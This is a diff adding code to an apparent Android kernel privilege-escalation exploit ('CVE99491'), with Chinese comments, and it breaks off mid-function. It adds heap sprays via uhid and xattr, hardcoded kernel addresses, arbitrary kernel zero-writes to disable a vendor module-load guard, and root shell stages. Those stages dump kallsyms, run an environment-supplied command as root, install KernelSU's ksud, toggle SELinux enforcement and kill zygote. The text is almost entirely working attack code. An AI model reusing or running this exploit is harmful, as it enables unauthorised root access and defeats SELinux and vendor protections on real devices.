@@ -1,0 +1,1636 @@
+diff -ruN release-src/upstream/src/exp.c release-src/exp-src/exp.c
+--- release-src/upstream/src/exp.c	2026-11-25 21:36:22.162999285 +0800
++++ release-src/exp-src/exp.c	2026-11-26 21:27:55.546999787 +0800
+@@ -120,6 +120,7 @@
+ #include <stdlib.h>
+ #include <string.h>
+ #include <sys/inotify.h>
++#include <sys/fsuid.h>
+ #include <sys/ioctl.h>
+ #include <sys/mman.h>
+ #include <sys/prctl.h>
+@@ -128,6 +129,7 @@
+ #include <sys/syscall.h>
+ #include <sys/utsname.h>
+ #include <sys/wait.h>
++#include <sys/xattr.h>
+ #include <time.h>
+ #include <unistd.h>
+ 
+@@ -151,6 +153,22 @@
+ #define SYM_UHID_WORKER   (g_prof.sym_uhid_worker)
+ #define SYM_IHE_DEFAULT   (g_prof.sym_ihe_default)
+ #define SYM_INJECT_EVENT  (g_prof.sym_inject_event)
++#define SYM_KPTR_RESTRICT 0xffffffc08254c218ULL
++#define SYM_KERNEL_BASE 0xffffffc080000000ULL
++#define SYM_MODULES 0xffffffc0825e7d18ULL
++#define SYM_KPROBE_TABLE 0xffffffc0827af6e8ULL
++#define SYM_LOAD_MODULE 0xffffffc080502e90ULL
++#define SYM_PRE_KRETPROBE 0xffffffc08055235cULL  /* pre_handler_kretprobe */
++#define KP_ADDR 0x28
++#define KP_NAME 0x30
++#define KP_PRE 0x40
++#define KP_POST 0x48
++#define KP_LIST 0x10
++#define KP_TABLE_BUCKETS 64
++#define MOD_LIST_OFF 0x8
++#define MOD_NAME_OFF 0x18
++#define MOD_MEM_OFF 0x1c0
++#define MOD_MEM_SIZE 72
+ #define SYM_SELINUX_STATE (g_prof.sym_selinux_state)
+ #define UHID_WAITQ_SELF   (g_prof.uhid_waitq_self)
+ #define INIT_CRED_ADDR    (g_prof.sym_init_cred)
+@@ -1009,8 +1027,10 @@
+     va_start(ap, fmt);
+     n = vsnprintf(b, sizeof(b), fmt, ap);
+     va_end(ap);
+-    if (n > 0)
++    if (n > 0) {
+         (void)!write(g_logfd, b, (size_t)n);
++        (void)!write(1, b, (size_t)n);   /* 同时镜像到 stdout，管道断了也能在日志里看到 */
++    }
+     (void)fsync(g_logfd);
+ }
+ #define PLOG(...) plog(__VA_ARGS__)
+@@ -1543,6 +1563,137 @@
+ 
+ static int spray_fd[CVE99491_SPRAY_PAIRS_MAX][2];
+ 
++/* uhid 喷射后端：UHID_CREATE2 的 report descriptor 走 kmemdup(GFP_KERNEL)，
++ * 非记账、落 kmalloc-2k，内容由我们控制；用 long item 把假 input_dev
++ * 的字节包进一个语法合法的描述符里。 */
++static int g_spray_uhid = 0;
++#define UHID_SPRAY_MAX 1800
++static int g_uhid_fds[UHID_SPRAY_MAX];
++static int g_uhid_n = 0;
++
++/* 把 payload 包装成合法 HID 描述符：long item 头只落在全零区
++ * (6, 264, 522, 780, 1038, 1296)，不覆盖 40/200/488/1504/1512 这些字段。 */
++static int uhid_wrap_desc(const unsigned char *src, int src_len,
++                          unsigned char *out, int cap) {
++    static const int hdr[] = {6, 264, 522, 780, 1038, 1296, 1554};
++    int len = src_len;
++    if (len > 1809) len = 1809;
++    if (len + 1 > cap) return -1;
++    memcpy(out, src, (size_t) len);
++    out[0] = 0x05; out[1] = 0x01; out[2] = 0x09; out[3] = 0x02;
++    out[4] = 0xA1; out[5] = 0x01;
++    for (int i = 0; i < 7; i++) {
++        int h = hdr[i];
++        int n = (i == 6) ? (len - (h + 3)) : 255;
++        if (h + 3 > len || n < 0 || n > 255) continue;
++        out[h] = 0xFE;
++        out[h + 1] = (unsigned char) n;
++        out[h + 2] = 0x01;
++    }
++    out[len] = 0xC0;
++    return len + 1;
++}
++
++static int uhid_spray_one(const unsigned char *payload) {
++    struct uhid_event ev;
++    unsigned char desc[4096];
++    int fd, rc;
++    if (g_uhid_n >= UHID_SPRAY_MAX) return -1;
++    rc = uhid_wrap_desc(payload, (int) g_prof.spray_len, desc, sizeof desc);
++    if (rc < 0) return -1;
++    fd = open("/dev/uhid", O_RDWR | O_CLOEXEC);
++    if (fd < 0) return -1;
++    memset(&ev, 0, sizeof ev);
++    ev.type = UHID_CREATE2;
++    snprintf((char *) ev.u.create2.name, sizeof ev.u.create2.name, "ks-%d", g_uhid_n);
++    memcpy(ev.u.create2.rd_data, desc, (size_t) rc);
++    ev.u.create2.rd_size = (unsigned) rc;
++    ev.u.create2.bus = BUS_USB;
++    ev.u.create2.vendor = 0x1d6b;
++    ev.u.create2.product = (unsigned short) (g_uhid_n + 1);
++    ev.u.create2.version = 1;
++    if (write(fd, &ev, sizeof ev) != (ssize_t) sizeof ev) {
++        close(fd);
++        return -1;
++    }
++    g_uhid_fds[g_uhid_n++] = fd;
++    return 0;
++}
++
++static void uhid_spray_drain(void) {
++    for (int i = 0; i < g_uhid_n; i++)
++        if (g_uhid_fds[i] >= 0) close(g_uhid_fds[i]);
++    g_uhid_n = 0;
++}
++
++/* xattr 喷射后端：setxattr 的 value 用 kmalloc(GFP_KERNEL)，不记账，
++ * 落进 kmalloc-2k，和被释放的 input_dev 同一个缓存。 */
++static int g_spray_xattr = 0;
++static unsigned long g_xattr_seq = 0;
++static int g_xattr_files = 0;
++
++static int xattr_one(const unsigned char *buf) {
++    char path[300], name[40];
++    unsigned long k = g_xattr_seq++;
++    snprintf(path, sizeof path, "%s/.xs/f%05lu", g_run_dir, k / 2);
++    if ((k % 2) == 0) {
++        int fd = open(path, O_CREAT | O_WRONLY | O_TRUNC, 0600);
++        if (fd < 0) return -1;
++        close(fd);
++        g_xattr_files = (int)(k / 2) + 1;
++    }
++    snprintf(name, sizeof name, "user.s%05lu", k);
++    return setxattr(path, name, buf, (size_t)g_prof.spray_len, 0);
++}
++
++static int xattr_setup(void) {
++    char dir[280], path[320];
++    unsigned char probe[64];
++    int fd;
++    snprintf(dir, sizeof dir, "%s/.xs", g_run_dir);
++    mkdir(dir, 0700);
++    snprintf(path, sizeof path, "%s/f00000", dir);
++    fd = open(path, O_CREAT | O_WRONLY | O_TRUNC, 0600);
++    if (fd < 0) return -1;
++    close(fd);
++    memset(probe, 0x41, sizeof probe);
++    if (setxattr(path, "user.probe", probe, sizeof probe, 0) != 0)
++        return -1;
++    removexattr(path, "user.probe");
++    unlink(path);
++    g_xattr_seq = 0;
++    g_xattr_files = 0;
++    return 0;
++}
++
++static void xattr_drain(void) {
++    char path[320];
++    for (int i = 0; i < g_xattr_files; i++) {
++        snprintf(path, sizeof path, "%s/.xs/f%05d", g_run_dir, i);
++        unlink(path);
++    }
++    g_xattr_seq = 0;
++    g_xattr_files = 0;
++}
++
++/* 诊断：记录喷射前后 kmalloc-2k / kmalloc-cg-2k 的活动对象数 */
++static long g_slab_k2_before = -1, g_slab_cg2_before = -1;
++static int g_slab_printed = 0;
++
++static void slab_count(long *k2, long *cg2) {
++    FILE *f = fopen("/proc/slabinfo", "r");
++    char line[512];
++    *k2 = *cg2 = -1;
++    if (!f) return;
++    while (fgets(line, sizeof line, f)) {
++        if (!strncmp(line, "kmalloc-2k ", 11))
++            *k2 = atol(line + 11);
++        else if (!strncmp(line, "kmalloc-cg-2k ", 14))
++            *cg2 = atol(line + 14);
++    }
++    fclose(f);
++}
++
+ static int spray_setup(void) {
+     /* 24 pairs x 2 MiB gives ~48 MiB of queued skbs, enough for the
+      * free-CPU local phase plus the all-CPU chunks and fallback. */
+@@ -1558,6 +1709,27 @@
+             setsockopt(spray_fd[p][e], SOL_SOCKET, SO_SNDBUF, &rcv, sizeof(rcv));
+         }
+     }
++    slab_count(&g_slab_k2_before, &g_slab_cg2_before);
++    {
++        const char *be = getenv("CVE99491_SPRAY");
++        if (be && strcmp(be, "uhid") == 0) {
++            g_spray_uhid = 1;
++            printf("[spray] backend=uhid rd_data (kmalloc-2k)\n");
++            PLOG("spray backend uhid\n");
++        } else if (!be || strcmp(be, "skb") != 0) {
++            if (xattr_setup() == 0) {
++                g_spray_xattr = 1;
++                printf("[spray] backend=xattr (kmalloc-2k)\n");
++                PLOG("spray backend xattr\n");
++            } else {
++                printf("[spray] xattr unavailable (%s), fallback skb\n",
++                       strerror(errno));
++                PLOG("xattr unavailable errno=%d\n", errno);
++            }
++        } else {
++            printf("[spray] backend=skb (socket)\n");
++        }
++    }
+     return 0;
+ }
+ 
+@@ -1580,6 +1752,19 @@
+         sched_setaffinity(0, sizeof(one), &one);
+         for (long i = 0; i < per_cpu; i++) {
+             int p = (int)(i % (long)g_prof.spray_pairs);
++            if (g_spray_uhid) {
++                if (uhid_spray_one(buf) != 0)
++                    break;
++                continue;
++            }
++            if (g_spray_xattr) {
++                if (xattr_one(buf) != 0) {
++                    perror("xattr set");
++                    sched_setaffinity(0, sizeof(saved), &saved);
++                    return -1;
++                }
++                continue;
++            }
+             if (write(spray_fd[p][0], buf, g_prof.spray_len) !=
+                 (ssize_t)g_prof.spray_len) {
+                 perror("spray write");
+@@ -1589,6 +1774,16 @@
+         }
+     }
+     sched_setaffinity(0, sizeof(saved), &saved);
++    if (!g_slab_printed && n >= 512) {
++        long k2, cg2;
++        slab_count(&k2, &cg2);
++        printf("[slab] kmalloc-2k %+ld (was %ld)  kmalloc-cg-2k %+ld (was %ld)\n",
++               k2 - g_slab_k2_before, g_slab_k2_before,
++               cg2 - g_slab_cg2_before, g_slab_cg2_before);
++        PLOG("slab delta k2=%ld cg2=%ld\n", k2 - g_slab_k2_before,
++             cg2 - g_slab_cg2_before);
++        g_slab_printed = 1;
++    }
+     return 0;
+ }
+ 
+@@ -1611,6 +1806,14 @@
+ /* Free every sprayed skb so the next attempt can reclaim the same slot. */
+ static void spray_drain(void) {
+     static unsigned char tmp[65536];
++    if (g_spray_uhid) {
++        uhid_spray_drain();
++        return;
++    }
++    if (g_spray_xattr) {
++        xattr_drain();
++        return;
++    }
+     for (int p = 0; p < (int)g_prof.spray_pairs; p++) {
+         if (spray_fd[p][1] < 0)
+             continue;
+@@ -3259,6 +3462,15 @@
+     return found;
+ }
+ 
++static unsigned long long oracle_own_req(void)
++{
++    if (g_spray_uhid)
++        return (unsigned long long)g_prof.spray_len + 1;
++    if (g_spray_xattr)
++        return (unsigned long long)g_prof.spray_len;
++    return g_prof.spray_skb_req;
++}
++
+ /* True if the raw ring has a kmalloc-2k record at `ptr` (allocation of
+  * any request size that rounds to 2048, which covers the 1664-byte skb
+  * data allocation). */
+@@ -3293,8 +3505,7 @@
+             if (data && total >= 40 && p + 40 <= end &&
+                 trace_u64(b, p + 16) == ptr &&
+                 trace_u64(b, p + 32) == 2048 &&
+-                (!g_prof.spray_skb_req ||
+-                 trace_u64(b, p + 24) == g_prof.spray_skb_req))
++                trace_u64(b, p + 24) == oracle_own_req())
+                 return 1;
+             if (total < 4)
+                 break;
+@@ -3400,8 +3611,7 @@
+                 } else if (found >= 0 && p + 40 <= end &&
+                            trace_u64(b, p + 16) == cand[found] &&
+                            trace_u64(b, p + 32) == 2048 &&
+-                           (!g_prof.spray_skb_req ||
+-                            trace_u64(b, p + 24) == g_prof.spray_skb_req)) {
++                           trace_u64(b, p + 24) == oracle_own_req()) {
+                     hit = 1;
+                 }
+             }
+@@ -4120,6 +4330,11 @@
+  * sets, 'X' turns the now-uid-0 child into /system/bin/sh, and 'K' runs the
+  * inline KernelSU loader in the child's patched cred.
+  */
++static int run_sh_logged(const char *body, const char *tag);
++static int install_ksud(void);
++static int module_present(const char *name);
++static void run_ksud_stage_child(void);
++
+ static int wait_child_main(void) {
+     static int quiet;
+     setvbuf(stdout, NULL, _IONBF, 0);
+@@ -4163,13 +4378,35 @@
+                            self_status_cap("CapBnd:"));
+             (void)!write(4, line, (size_t)len);
+         } else if (c == 'X') {
++            const char *post = getenv("CVE99491_POST");
++
++            if (post && *post)
++                execl("/system/bin/sh", "sh", "-c", post, (char *)NULL);
+             execl("/system/bin/sh", "sh", "-c",
+                   "id; echo ---; getenforce; echo ---; "
+                   "grep -E '^(Uid|Gid|CapInh|CapPrm|CapEff|CapBnd):' "
+-                  "/proc/self/status",
++                  "/proc/self/status; "
++                  "cat /proc/kallsyms > /data/local/tmp/cve99491/kallsyms.txt 2>/dev/null; "
++                  "echo \"KSYM $(wc -l < /data/local/tmp/cve99491/kallsyms.txt 2>/dev/null)\"",
+                   (char *)NULL);
+             _exit(3);
+         } else if (c == 'K') {
++            /* 此时已是 uid 0 + 全 caps + SELinux 宽容，把 kallsyms 导出来 */
++            if (getenv("CVE99491_DUMP_VR"))
++                (void)system(
++                    "mkdir -p /data/local/tmp/cve99491; "
++                    "{ echo '== vr sections'; "
++                    "  for f in /sys/module/vr/sections/*; do "
++                    "    echo \"$f $(cat $f 2>&1)\"; done; "
++                    "  echo '== proc modules vr'; grep '^vr ' /proc/modules; "
++                    "  echo '== vr params'; ls /sys/module/vr/parameters 2>&1; "
++                    "  echo '== kprobe_table'; grep -E ' kprobe_table$| kprobe_insn' /proc/kallsyms; "
++                    "} > /data/local/tmp/cve99491/vr_recon.txt 2>&1; "
++                    "cat /data/local/tmp/cve99491/vr_recon.txt");
++            if (getenv("CVE99491_DUMP_KSYM"))
++                (void)system("mkdir -p /data/local/tmp/cve99491; "
++                            "cat /proc/kallsyms > /data/local/tmp/cve99491/kallsyms.txt 2>/dev/null; "
++                            "printf 'KSYM %s\n' \"$(wc -l < /data/local/tmp/cve99491/kallsyms.txt 2>/dev/null)\"");
+             const char *sv = getenv("CVE99491_SLIDE");
+             const char *syms = getenv("CVE99491_SYMS");
+             unsigned long long slide = sv ? strtoull(sv, NULL, 0) : 0;
+@@ -4188,12 +4425,70 @@
+             }
+             if (!strstr(ctx, SELINUX_SHELL) || selinux_enforce_now() != 0)
+                 pre = 0;
+-            if (pre)
++            if (pre) {
++                /* 按 familiar 的顺序：permissive 窗口内先 install，再装载。
++                 * 模块 init 会恢复 enforcing，之后再 install 就被 SELinux 挡。 */
++                (void)install_ksud();
++                (void)run_sh_logged(
++                    "echo install; "
++                    "if [ -x \"$K\" ]; then cp -f \"$K\" /data/adb/ksud && "
++                    "chmod 755 /data/adb/ksud && echo 'copied ksud -> /data/adb/ksud'; fi; "
++                    "$K install", "install");
+                 rc = ksu_boot_inline(&g_prof, &g_ksu_feat, slide, syms) == 0
+                          ? 0 : -1;
++                if (rc != 0 && (module_present("dshtestx") ||
++                                module_present("kernelsu")))
++                    rc = 0;   /* EEXIST 但模块确实在：不算失败 */
++            }
++            if (rc == 0) {
++                /* 装载成功后留一个孙进程：它继承 uid=0，延时等父进程重开
++                 * permissive，然后自己跑收尾（不依赖命令管道，避免管道被
++                 * 关闭/EPIPE 导致命令丢失）。 */
++                pid_t g = fork();
++
++                if (g == 0) {
++                    usleep(1500000);
++                    /* 只做 root 必需的收尾：挂模块 + 起服务。
++                     * 不碰 zygote —— 那会触发软重启，而且只有 Zygisk 注入
++                     * 才需要，属于下一阶段。familiar 也是不重启 zygote 的。 */
++                    /* 模块安装：把用户放进 modules/ 的 zip 直接装进 /data/adb/modules，
++                     * 不经过 su —— sucompat 未生效时这是唯一可行的路子。 */
++                    (void)run_sh_logged(
++                        "echo scan; mkdir -p /data/adb/modules; n=0; "
++                        "for z in /sdcard/Download/DSH-Go/modules/*.zip; do "
++                        "  [ -f \"$z\" ] || continue; echo \"install $z\"; "
++                        "  $K module install \"$z\" 2>&1; n=$((n+1)); done; "
++                        "echo \"modules installed=$n\"; "
++                        "echo '== ksu module params =='; "
++                        "for d in dshtestx kernelsu ksu; do P=/sys/module/$d/parameters; "
++                        "  [ -d $P ] || continue; echo \"dir=$P\"; "
++                        "  for f in $P/*; do echo \"  $(basename $f)=$(cat $f 2>&1)\"; done; "
++                        "  echo 1 > $P/allow_shell 2>&1 && echo 'set allow_shell=1'; "
++                        "  echo \"  after: $(cat $P/allow_shell 2>&1)\"; "
++                        "done; "
++                        "ls -l /data/adb/modules 2>&1; "
++                        "echo post-fs-data; $K post-fs-data 2>&1; "
++                        "echo services; $K services 2>&1; "
++                        "if [ \"$n\" -gt 0 ]; then echo 'restart zygote (modules)'; "
++                        "  setprop ctl.restart zygote 2>&1 || "
++                        "  kill -9 $(pidof zygote64) $(pidof zygote) 2>/dev/null; fi; "
++                        "id",
++                        "stage");
++                    _exit(0);
++                }
++            }
+             snprintf(rep, sizeof(rep), "K %d %d\n", rc, errno);
+             (void)!write(4, rep, strlen(rep));
+             _exit(rc == 0 ? 0 : 1);
++        } else if (c == 'S') {
++            /* 父进程已经用写链重开 permissive，这里以 uid=0 跑收尾。 */
++            (void)run_sh_logged("echo post-fs-data; $K post-fs-data; "
++                                "echo services; $K services; "
++                                "setprop ctl.restart zygote || "
++                                "kill -9 $(pidof zygote64) $(pidof zygote) "
++                                "2>/dev/null; sleep 2", "stage");
++            (void)!write(4, "S 0\n", 4);
++            _exit(0);
+         } else if (c == 'Q') {
+             _exit(0);
+         }
+@@ -4317,6 +4612,427 @@
+      * place, so commit_creds() sees cred == real_cred.  A detached holder
+      * records PARKED and keeps the armed descriptors alive.
+      */
++/* --- operator-specified zero writes (guard neutralisation) ----------- */
++/*
++ * The only kernel write this exploit guarantees is an 8-byte zero store
++ * (EV_SYN) or a 4-byte EV_ABS store.  Neutralising the vendor module-load
++ * guard is exactly a list of pointer fields that must become NULL, so the
++ * operator passes absolute addresses with --zero=A,B,C and every write is
++ * read back before the next one runs.  A target whose value does not read
++ * back as zero aborts the stage; nothing is written blind.
++ */
++#define ZERO_MAX 24
++static unsigned long long g_guard_bss;
++static unsigned long long g_zero_addr[ZERO_MAX];
++static int g_zero_n;
++
++static int parse_zero_list(const char *s) {
++    while (*s && g_zero_n < ZERO_MAX) {
++        char *end = NULL;
++        unsigned long long v = strtoull(s, &end, 0);
++
++        if (end == s)
++            return -1;
++        if (v < 0xffff000000000000ULL) {
++            fprintf(stderr, "[-] --zero: %#llx is not a kernel pointer\n", v);
++            return -1;
++        }
++        g_zero_addr[g_zero_n++] = v;
++        s = end;
++        while (*s == ',' || *s == ' ' || *s == '\t')
++            s++;
++    }
++    return g_zero_n > 0 ? 0 : -1;
++}
++
++static int zero_read8(struct pchain *pc, unsigned long long tgt,
++                      long spray_n, unsigned long long *out) {
++    unsigned char prev[16], buf[16];
++
++    memset(prev, 0xAA, sizeof prev);
++    if (read_static(pc, tgt, prev, buf, 8, spray_n) != 0)
++        return -1;
++    *out = ld64(buf);
++    return 0;
++}
++
++static int zero_one(struct pchain *pc, unsigned long long tgt, long spray_n) {
++    unsigned long long before = 0, after = 0;
++    int t, ok = 0;
++
++    if (zero_read8(pc, tgt, spray_n, &before) != 0) {
++        printf("[-] zero %#llx: pre-read failed\n", tgt);
++        return -1;
++    }
++    for (t = 0; t < 3 && !ok; t++) {
++        int rc;
++
++        if (g_uchain) {
++            rc = uchain_re(pc, tgt, EV_SYN, 0, 0);
++        } else {
++            rc = pchain_re(pc, tgt, EV_SYN, SYN_REPORT, 0, spray_n);
++            if (rc == 0)
++                spray_drain();
++        }
++        if (rc != 0) {
++            usleep(1000);
++            continue;
++        }
++        if (zero_read8(pc, tgt, spray_n, &after) == 0 && after == 0)
++            ok = 1;
++        usleep(1000);
++    }
++    printf("%c zero %#llx: %#llx -> %#llx (try %d)\n", ok ? '+' : '-',
++           tgt, before, after, t);
++    PLOG("zero %#llx before=%#llx after=%#llx ok=%d\n", tgt, before, after, ok);
++    return ok ? 0 : -1;
++}
++
++/* 把 ksud 装到 /data/adb/ksud。
++ * KSU 的 sucompat 在内核里把 execve("su") 改写成执行 /data/adb/ksud，
++ * 这个文件不存在时 su 就永远 inaccessible。提权窗口内是唯一能装它的时机。 */
++/* 模块是否已在 /proc/modules 里（名字可能被改过）。 */
++static int module_present(const char *name) {
++    FILE *f = fopen("/proc/modules", "r");
++    char line[256];
++    int hit = 0;
++
++    if (!f)
++        return 0;
++    while (fgets(line, sizeof line, f)) {
++        if (!strncmp(line, name, strlen(name)) && line[strlen(name)] == ' ') {
++            hit = 1;
++            break;
++        }
++    }
++    fclose(f);
++    return hit;
++}
++
++/* 收尾：趁本进程仍是 root，直接跑 ksud 的阶段，不经过 su。
++ * late-load 绕过了正常启动流程，post-fs-data / services 一次都没执行，
++ * 不补这两步模块脚本和 Zygisk 注入都不会发生。 */
++/* 跑一段 shell，输出先落盘再回读（子进程的 stdio 可能被重定向到 /dev/null）。 */
++static int run_sh_logged(const char *body, const char *tag) {
++    char cmd[2048], logp[256];
++    pid_t p;
++    int st = 0;
++
++    snprintf(logp, sizeof logp, "%s/%s.log", g_run_dir, tag);
++    snprintf(cmd, sizeof cmd,
++             "exec >%s 2>&1; "
++             "for P in com.rifsxd.ksunext me.weishu.kernelsu com.sukisu.ultra "
++             "com.sukisu.nova com.resukisu.resukisu; do "
++             "  A=$(pm path $P 2>/dev/null | head -1 | sed 's/^package://'); "
++             "  [ -n \"$A\" ] || continue; "
++             "  L=\"$(dirname \"$A\")/lib/arm64/libksud.so\"; "
++             "  [ -x \"$L\" ] && { echo \"manager-ksud=$P\"; K=\"$L\"; break; }; "
++             "done; "
++             "[ -n \"$K\" ] || K=/data/adb/ksu/bin/ksud; "
++             "[ -x \"$K\" ] || K=%s/ksud; "
++             "echo \"ksud=$K\"; %s; echo \"[%s] exit=$?\"",
++             logp, g_run_dir, body, tag);
++    fflush(NULL);
++    p = fork();
++    if (p == 0) {
++        execl("/system/bin/sh", "sh", "-c", cmd, (char *)NULL);
++        _exit(127);
++    }
++    if (p > 0) {
++        FILE *f;
++
++        (void)waitpid(p, &st, 0);
++        f = fopen(logp, "r");
++        if (f) {
++            char line[400];
++
++            while (fgets(line, sizeof line, f)) {
++                printf("[%s] %s", tag, line);
++                PLOG("%s| %s", tag, line);
++            }
++            fclose(f);
++        }
++    }
++    return WIFEXITED(st) ? WEXITSTATUS(st) : -1;
++}
++
++static void run_ksud_stage_child(void) {
++    char cmd[2048], logp[256];
++    pid_t p;
++
++    snprintf(logp, sizeof logp, "%s/stage.log", g_run_dir);
++    /* 子进程的 stdout/stderr 有可能被重定向到 /dev/null，所以整段输出先落盘，
++     * 结束后由父进程读回来再 PLOG，保证一定能看到。 */
++    snprintf(cmd, sizeof cmd,
++             "exec >%s 2>&1; "
++             "setenforce 0 2>&1; echo \"start enforce=$(getenforce 2>&1)\" ; "
++             "K=/data/adb/ksu/bin/ksud; [ -x $K ] || K=%s/ksud; "
++             "echo \"ksud=$K uid=$(id -u) euid=$(id -u)\" ; "
++             "echo \"/data/adb: $(ls -ld /data/adb 2>&1)\" ; "
++             "echo \"type=$(stat -c '%%F' /data/adb 2>&1) link=$(readlink /data/adb 2>&1)\" ; "
++             "echo \"mountpt=$(grep -c ' /data/adb ' /proc/mounts 2>/dev/null)\" ; "
++             "if [ -d /data/adb ]; then echo '== install =='; $K install; "
++             "else echo '== /data/adb 不是目录，跳过 install =='; fi; "
++             "echo '== post-fs-data =='; $K post-fs-data; "
++             "echo '== services =='; $K services; "
++             "setprop ctl.restart zygote || kill -9 $(pidof zygote64) $(pidof zygote) 2>/dev/null; "
++             "sleep 2; "
++             "setenforce 1; echo 1 > /sys/fs/selinux/enforce; "
++             "echo \"enforce=$(getenforce 2>&1)\" ; "
++             "echo '== stage done =='",
++             logp, g_run_dir);
++    PLOG("stage cmd: %s\n", cmd);
++    fflush(NULL);
++    p = fork();
++    if (p == 0) {
++        execl("/system/bin/sh", "sh", "-c", cmd, (char *)NULL);
++        _exit(127);
++    }
++    if (p > 0) {
++        int st = 0;
++        FILE *f;
++
++        (void)waitpid(p, &st, 0);
++        printf("[stage] child exit=%d\n", WIFEXITED(st) ? WEXITSTATUS(st) : -1);
++        PLOG("stage child exit=%d\n", WIFEXITED(st) ? WEXITSTATUS(st) : -1);
++        f = fopen(logp, "r");
++        if (f) {
++            char line[400];
++
++            while (fgets(line, sizeof line, f)) {
++                printf("[stage] %s", line);
++                PLOG("stage| %s", line);
++            }
++            fclose(f);
++        } else {
++            printf("[stage] 读不到 %s\n", logp);
++            PLOG("stage log missing\n");
++        }
++    }
++}
++
++static void run_ksud_stage(struct anchor *a, unsigned long long base,
++                           unsigned long long slide) {
++    char cmd[2048];
++    pid_t p;
++
++    snprintf(cmd, sizeof cmd,
++             "K=/data/adb/ksud; [ -x $K ] || K=%s/ksud; "
++             "echo \"[stage] ksud=$K\"; "
++             "echo '[stage] install'; $K install 2>&1 | tail -6; "
++             "echo '[stage] post-fs-data'; $K post-fs-data 2>&1 | tail -6; "
++             "$K services 2>&1 | tail -6; "
++             "setprop ctl.restart zygote 2>&1 || { "
++             "echo '[stage] ctl.restart 失败，改为杀 zygote 让 init 拉起'; "
++             "kill -9 $(pidof zygote64) $(pidof zygote) 2>/dev/null; }; "
++             "sleep 2; echo \"[stage] done\"",
++             g_run_dir);
++    /* ctl.* 属性要 init 域权限，Enforcing 下 setprop 会被拒。 */
++    if (selinux_enforce_now() != 0) {
++        int t = 0;
++
++        (void)selinux_off_uchain(a, base, slide, &t);
++        usleep(20000);
++        printf("[stage] pre-stage enforcing=%d\n", selinux_enforce_now());
++        PLOG("stage enforcing=%d\n", selinux_enforce_now());
++    }
++    fflush(NULL);
++    p = fork();
++    if (p == 0) {
++        execl("/system/bin/sh", "sh", "-c", cmd, (char *)NULL);
++        _exit(127);
++    }
++    if (p > 0) {
++        int st = 0;
++
++        (void)waitpid(p, &st, 0);
++        printf("[stage] exit=%d\n", WIFEXITED(st) ? WEXITSTATUS(st) : -1);
++        PLOG("ksud stage exit=%d\n", WIFEXITED(st) ? WEXITSTATUS(st) : -1);
++    }
++}
++
++static int install_ksud(void) {
++    char src[512];
++    const char *dst = "/data/adb/ksud";
++    FILE *in, *out;
++    char buf[65536];
++    size_t n;
++    struct stat st;
++
++    snprintf(src, sizeof src, "%s/ksud", g_run_dir);
++    if (stat(src, &st) != 0) {
++        printf("[ksud] 源不存在: %s\n", src);
++        PLOG("ksud src missing\n");
++        return -1;
++    }
++    /* 权限检查看 fsuid 而不是 uid：本程序是「保留 euid、只改 fsuid」的模式，
++     * 这里必须显式把 fsuid 落到 0，否则 0700 的 /data/adb 会 EACCES。 */
++    (void)setfsuid(0);
++    (void)setfsgid(0);
++
++    if (mkdir("/data/adb", 0700) != 0) {
++        int e = errno;
++
++        printf("[ksud] mkdir /data/adb errno=%d (%s)\n", e, strerror(e));
++        PLOG("mkdir /data/adb errno=%d\n", e);
++    }
++    in = fopen(src, "rb");
++    if (!in) {
++        printf("[ksud] 打不开源\n");
++        return -1;
++    }
++    out = fopen(dst, "wb");
++    if (!out) {
++        int e = errno;
++
++        fclose(in);
++        printf("[ksud] 写 %s 失败 errno=%d (%s)\n", dst, e, strerror(e));
++        PLOG("ksud dst open fail errno=%d\n", e);
++        return -1;
++    }
++    while ((n = fread(buf, 1, sizeof buf, in)) > 0)
++        if (fwrite(buf, 1, n, out) != n)
++            break;
++    fclose(in);
++    fclose(out);
++    (void)chmod(dst, 0755);
++    printf("[ksud] 已安装 %s (%lu bytes)\n", dst, (unsigned long)st.st_size);
++    PLOG("ksud installed %lu\n", (unsigned long)st.st_size);
++    return 0;
++}
++
++/* 守卫的 kallsyms_open 钩子清掉之后，/proc/kallsyms 可能重新给出真地址
++ * （含模块符号）。只读，不改任何东西。 */
++static void kallsyms_probe(void) {
++    FILE *f = fopen("/proc/kallsyms", "r");
++    char line[256];
++    int n = 0;
++
++    if (!f) {
++        printf("[ksym] /proc/kallsyms 打不开\n");
++        PLOG("ksym open fail\n");
++        return;
++    }
++    while (n < 40 && fgets(line, sizeof line, f)) {
++        if (strstr(line, "hooks_defend")) {
++            printf("[ksym] %s", line);
++            PLOG("ksym %s", line);
++            n++;
++        }
++    }
++    fclose(f);
++    printf("[ksym] hits=%d\n", n);
++    PLOG("ksym hits=%d\n", n);
++}
++
++/* 守卫的 modules_open / module_sect_read 钩子被清掉之后，这两个接口能读到
++ * 真实地址。用来把 notifier 回调归属到具体模块。 */
++static unsigned long long proc_mod_base(const char *want) {
++    FILE *f = fopen("/proc/modules", "r");
++    char line[512];
++    unsigned long long out = 0;
++
++    if (!f)
++        return 0;
++    while (fgets(line, sizeof line, f)) {
++        char *p = line, *last = NULL, *q;
++
++        if (strncmp(line, want, strlen(want)) != 0)
++            continue;
++        if (line[strlen(want)] != ' ')
++            continue;
++        while ((q = strstr(p, "0x")) != NULL) {
++            last = q;
++            p = q + 2;
++        }
++        if (last)
++            out = strtoull(last, NULL, 16);
++        break;
++    }
++    fclose(f);
++    return out;
++}
++
++/* 走 modules 链表按名字取模块加载基址（不依赖 /proc/modules 和
++ * sections/，那两个即使钩子清了也读不到）。 */
++static unsigned long long mod_base_by_name(struct pchain *pc,
++                                           unsigned long long slide,
++                                           long spray_n, const char *want) {
++    const unsigned long long head = 0xffffffc0825e7d18ULL + slide;
++    unsigned char prev[64], out[64];
++    unsigned long long node = 0, found = 0;
++    int i;
++
++    memset(prev, 0, sizeof prev);
++    if (read_static(pc, head, prev, out, 8, spray_n) != 0)
++        return 0;
++    memcpy(&node, out, 8);
++    for (i = 0; i < 600 && node && node != head; i++) {
++        unsigned long long mod = node, base = 0, next = 0;
++        char name[57];
++
++        memset(prev, 0, sizeof prev);
++        if (read_static(pc, mod + 24, prev, out, 56, spray_n) != 0)
++            break;
++        memcpy(name, out, 56);
++        name[56] = 0;
++        if (!strncmp(name, want, strlen(want)) && !name[strlen(want)]) {
++            memset(prev, 0, sizeof prev);
++            if (read_static(pc, mod + 448, prev, out, 8, spray_n) == 0) {
++                memcpy(&base, out, 8);
++                found = base;
++            }
++            break;
++        }
++        memset(prev, 0, sizeof prev);
++        if (read_static(pc, node, prev, out, 8, spray_n) != 0)
++            break;
++        memcpy(&next, out, 8);
++        node = next;
++    }
++    return found;
++}
++
++static unsigned long long sect_base(const char *mod, const char *sec) {
++    char path[160];
